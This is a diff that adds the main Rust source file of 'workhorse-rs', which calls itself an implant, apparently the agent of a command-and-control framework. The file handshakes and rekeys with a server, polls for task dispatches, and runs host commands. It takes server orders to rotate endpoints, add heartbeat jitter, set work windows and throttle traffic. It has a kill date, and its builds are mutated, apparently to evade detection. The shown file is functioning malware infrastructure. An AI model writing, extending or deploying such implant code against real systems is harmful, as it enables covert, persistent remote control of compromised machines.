@@ -1,0 +1,293 @@
+mod capability;
+mod client;
+mod config;
+mod noise;
+mod pb;
+mod runtime;
+mod serverkey;
+mod wire;
+
+#[cfg(test)]
+mod tests;
+
+mod embedded {
+    include!(concat!(env!("OUT_DIR"), "/embedded_config.rs"));
+}
+
+use std::time::Duration;
+
+use prost::Message;
+
+use crate::client::{Client, ClientError};
+use crate::config::ImplantConfig;
+use crate::runtime::{AcceptOutcome, TaskRuntime};
+
+pub fn agent_version() -> String {
+    let base = "workhorse/0.1.0-m5";
+    if embedded::MUTATION_SALT.is_empty() && embedded::MUTATION_LEVEL == 0 {
+        base.to_string()
+    } else {
+        format!("{base}+{}.rust", embedded::MUTATION_LEVEL)
+    }
+}
+
+fn parse_args() -> (Option<String>, bool) {
+    let mut config_path = None;
+    let mut self_test = false;
+    let mut args = std::env::args().skip(1);
+    while let Some(arg) = args.next() {
+        match arg.as_str() {
+            "-config" | "--config" => config_path = args.next(),
+            "-self-test" | "--self-test" => self_test = true,
+            "-h" | "--help" => {
+                println!("workhorse-rs: -config <path> | -self-test");
+                std::process::exit(0);
+            }
+            _ => {}
+        }
+    }
+    (config_path, self_test)
+}
+
+async fn run_self_test(cfg: &ImplantConfig) -> Result<(), String> {
+    let _ = cfg.keys()?;
+    for cap in ["linux.whoami", "linux.hostname"] {
+        let res = capability::execute(cap, b"{}").await.map_err(|e| format!("{cap}: {}", e.detail))?;
+        if res.payload.is_empty() {
+            return Err(format!("{cap} returned empty payload"));
+        }
+    }
+    Ok(())
+}
+
+fn frame_type(frame: &pb::Frame) -> i32 {
+    frame.header.as_ref().map(|h| h.r#type).unwrap_or(0)
+}
+
+fn handle_frame(
+    client: &mut Client,
+    rt: &mut TaskRuntime,
+    frame: pb::Frame,
+    pending_results: &mut Vec<pb::TaskResult>,
+    pending_controls: &mut Vec<pb::ControlMessage>,
+) {
+    let ftype = frame_type(&frame);
+    if ftype == pb::FrameType::Control as i32 {
+        let Ok(cm) = pb::ControlMessage::decode(frame.payload.as_slice()) else {
+            eprintln!("bad control frame");
+            return;
+        };
+        match cm.body {
+            Some(pb::control_message::Body::UpdateEndpoints(upd)) => {
+                client.set_endpoints(&upd.endpoints);
+                eprintln!("endpoints updated count={} generation={}", upd.endpoints.len(), upd.rollout_generation);
+            }
+            Some(pb::control_message::Body::HeartbeatPolicy(hp)) => match client.apply_heartbeat_policy(&hp) {
+                Ok(()) => eprintln!(
+                    "heartbeat policy applied sleep_sec={} jitter_pct={} long_tail_pct={} work_window={:?}",
+                    client.sleep_sec, client.jitter_pct, client.long_tail_pct, client.work_window
+                ),
+                Err(e) => eprintln!("heartbeat policy rejected: {e}"),
+            },
+            Some(pb::control_message::Body::KeyEpochNotice(kn)) => {
+                if kn.key_epoch > client.epoch {
+                    client.rekey_to = kn.key_epoch;
+                    eprintln!("server requested transport rekey target_epoch={}", client.rekey_to);
+                }
+            }
+            Some(pb::control_message::Body::ServerKeyUpdate(su)) => match client.apply_server_key_update(&su) {
+                Ok(true) => eprintln!("server key update adopted server_key_epoch={} rekey_target={}", su.epoch, client.rekey_to),
+                Ok(false) => {}
+                Err(e) => eprintln!("server key update rejected epoch={} err={e}", su.epoch),
+            },
+            Some(pb::control_message::Body::TrafficPolicy(tp)) => {
+                client.blob_kbps = tp.blob_kbps;
+                client.tasks_per_min = tp.tasks_per_min;
+                eprintln!("traffic policy applied blob_kbps={} tasks_per_min={}", client.blob_kbps, client.tasks_per_min);
+            }
+            Some(pb::control_message::Body::CancelTask(cancel)) => {
+                let (cached, reply) = rt.cancel(&cancel.task_id);
+                if let Some(res) = cached {
+                    pending_results.push(res);
+                }
+                if let Some(tc) = reply {
+                    pending_controls.push(pb::ControlMessage { body: Some(pb::control_message::Body::TaskCancelled(tc)) });
+                }
+            }
+            Some(pb::control_message::Body::ProbeTaskState(probe)) => {
+                let reply = rt.probe(&probe.task_id);
+                pending_controls.push(pb::ControlMessage { body: Some(pb::control_message::Body::TaskStateReply(reply)) });
+            }
+            _ => {}
+        }
+        return;
+    }
+    if ftype != pb::FrameType::Task as i32 {
+        return;
+    }
+    let Ok(dispatch) = pb::TaskDispatch::decode(frame.payload.as_slice()) else {
+        eprintln!("bad task dispatch");
+        return;
+    };
+    let id = dispatch.task_id.clone();
+    if id.is_empty() {
+        return;
+    }
+    match rt.accept(dispatch) {
+        AcceptOutcome::Started => eprintln!("task accepted task_id={id}"),
+        AcceptOutcome::Queued => eprintln!("task queued task_id={id}"),
+        AcceptOutcome::Duplicate => eprintln!("duplicate task dispatch ignored task_id={id}"),
+        AcceptOutcome::Cancelled => eprintln!("task dispatch skipped: cancelled {id}"),
+        AcceptOutcome::Cached(res) => pending_results.push(res),
+        AcceptOutcome::QueueFull(res) => {
+            eprintln!("task queue full task_id={id}");
+            pending_results.push(res);
+        }
+    }
+}
+
+async fn run(mut client: Client, cfg: &ImplantConfig) -> Result<(), String> {
+    let (mut rt, mut result_rx, notify) = TaskRuntime::new(cfg.max_concurrent_tasks as usize);
+    let mut pending_results: Vec<pb::TaskResult> = Vec::new();
+    let mut pending_controls: Vec<pb::ControlMessage> = Vec::new();
+    let mut backoff = Duration::from_secs(1);
+    let max_backoff = Duration::from_secs(15);
+    loop {
+        if cfg.kill_date_reached(capability::now_unix()) {
+            return Err("implant: kill date reached".into());
+        }
+        while let Ok(done) = result_rx.try_recv() {
+            rt.on_completed(done, &mut pending_results);
+        }
+        if client.session_id.is_empty() {
+            match client.handshake(0).await {
+                Ok(()) => {
+                    backoff = Duration::from_secs(1);
+                    eprintln!("session established session_id={} key_epoch={}", client.session_id, client.epoch);
+                }
+                Err(ClientError::TransportLost) | Err(ClientError::EpochConflict) => {
+                    tokio::time::sleep(backoff).await;
+                    backoff = (backoff * 2).min(max_backoff);
+                    continue;
+                }
+                Err(e) => {
+                    eprintln!("handshake failed: {e} retry_in={}s", backoff.as_secs_f64());
+                    tokio::time::sleep(backoff).await;
+                    backoff = (backoff * 2).min(max_backoff);
+                    continue;
+                }
+            }
+        }
+        if client.epoch > 0 && client.rekey_to <= client.epoch && client.should_rekey() {
+            client.rekey_to = client.epoch + 1;
+        }
+        if client.rekey_to > client.epoch {
+            let target = client.rekey_to;
+            match client.handshake(target).await {
+                Ok(()) => eprintln!(
+                    "transport rekeyed session_id={} key_epoch={} server_key_epoch={}",
+                    client.session_id, client.epoch, client.server_key_epoch
+                ),
+                Err(ClientError::EpochConflict) => {
+                    eprintln!("rekey epoch conflict; resetting transport");
+                    client.reset_transport();
+                    rt.abort_all();
+                    pending_results.clear();
+                    pending_controls.clear();
+                    continue;
+                }
+                Err(e) => {
+                    eprintln!("rekey handshake failed target_epoch={target} err={e}");
+                    tokio::time::sleep(Duration::from_secs(1)).await;
+                    continue;
+                }
+            }
+        }
+        let bundle = match client.build_poll_bundle(&pending_results, &pending_controls) {
+            Ok(b) => b,
+            Err(e) => {
+                eprintln!("build poll bundle failed: {e}");
+                tokio::time::sleep(Duration::from_secs(1)).await;
+                continue;
+            }
+        };
+        match client.poll(&bundle).await {
+            Ok(resp) => {
+                pending_results.clear();
+                pending_controls.clear();
+                for frame in resp.frames {
+                    handle_frame(&mut client, &mut rt, frame, &mut pending_results, &mut pending_controls);
+                }
+            }
+            Err(ClientError::TransportLost) => {
+                eprintln!("transport lost; re-handshaking");
+                rt.abort_all();
+                pending_results.clear();
+                pending_controls.clear();
+                client.reset_transport();
+                continue;
+            }
+            Err(e) => {
+                eprintln!("poll failed: {e}");
+                tokio::time::sleep(Duration::from_secs(1)).await;
+                continue;
+            }
+        }
+        while let Ok(done) = result_rx.try_recv() {
+            rt.on_completed(done, &mut pending_results);
+        }
+        let delay = if !pending_results.is_empty() || !pending_controls.is_empty() {
+            Duration::from_millis(50)
+        } else if rt.active() {
+            if rt.interactive_boosted() { Duration::from_millis(100) } else { Duration::from_millis(300) }
+        } else {
+            client.idle_sleep()
+        };
+        tokio::select! {
+            _ = tokio::time::sleep(delay) => {}
+            _ = notify.notified() => {}
+        }
+    }
+}
+
+#[tokio::main]
+async fn main() {
+    let (config_path, self_test) = parse_args();
+    let cfg = match ImplantConfig::load(config_path.as_deref()) {
+        Ok(c) => c,
+        Err(e) => {
+            eprintln!("load config failed: {e}");
+            std::process::exit(1);
+        }
+    };
+    if self_test {
+        match run_self_test(&cfg).await {
+            Ok(()) => {
+                println!("self-test ok version={} listener={}", agent_version(), cfg.listener_id);
+            }
+            Err(e) => {
+                eprintln!("self-test failed: {e}");
+                std::process::exit(1);
+            }
+        }
+        return;
+    }
+    if cfg.kill_date_reached(capability::now_unix()) {
+        eprintln!("kill date reached");
+        std::process::exit(1);
+    }
+    let client = match Client::new(cfg.clone()) {
+        Ok(c) => c,
+        Err(e) => {
+            eprintln!("init client failed: {e}");
+            std::process::exit(1);
+        }
+    };
+    match run(client, &cfg).await {
+        Ok(()) => {}
+        Err(e) => {
+            eprintln!("implant exited: {e}");
+            std::process::exit(1);
+        }
+    }
+}
